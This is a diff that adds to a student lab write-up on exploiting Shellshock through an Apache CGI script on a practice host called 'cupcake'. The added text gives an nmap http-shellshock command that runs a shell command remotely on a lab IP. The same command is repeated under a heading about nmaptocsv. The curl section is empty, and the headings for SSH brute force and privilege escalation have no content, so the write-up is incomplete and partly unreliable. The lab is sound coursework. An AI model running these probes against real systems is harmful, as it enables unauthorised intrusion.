@@ -33,7 +33,26 @@ Shell Shock cgi-bin exploit on apache and remote code execution with ssh.
 
 ### Deliverable 11 
 
+**How you determined the versions of the two services exposed by cupcake**
+To determine the two services exposed by cupcake I ran the following nmap command.
+```
+sudo nmap -sV -p 80 --script http-shellshock --script-args uri=/cgi-bin/status,cmd="echo ; echo ; /usr/bin/uname -s" <target ip> -oG exploitOutput.txt
+```
 
+**How you dealt with parsing nmap result with nmaptocsv**
+I used the following nmaptocsv command to convert the scan results to csv.
+```
+sudo nmap -sV -p 80 --script http-shellshock --script-args uri=/cgi-bin/status,cmd="echo ; echo ; /usr/bin/uname -s" 10.0.5.23 -oG exploitOutput.txt
+```
+
+**The techniques you used to invoke remote code execution**
+I used the following curl commands to invoke remote code execution.
+```
+```
+
+**The generation of a list of passwords and subsequent ssh bruteforce**
+**Transfer of files using python and wget or any other mechanism you chose**
+**Compiling and running a privilege escalation exploit (It can be different than the demo!)**
 
 
 
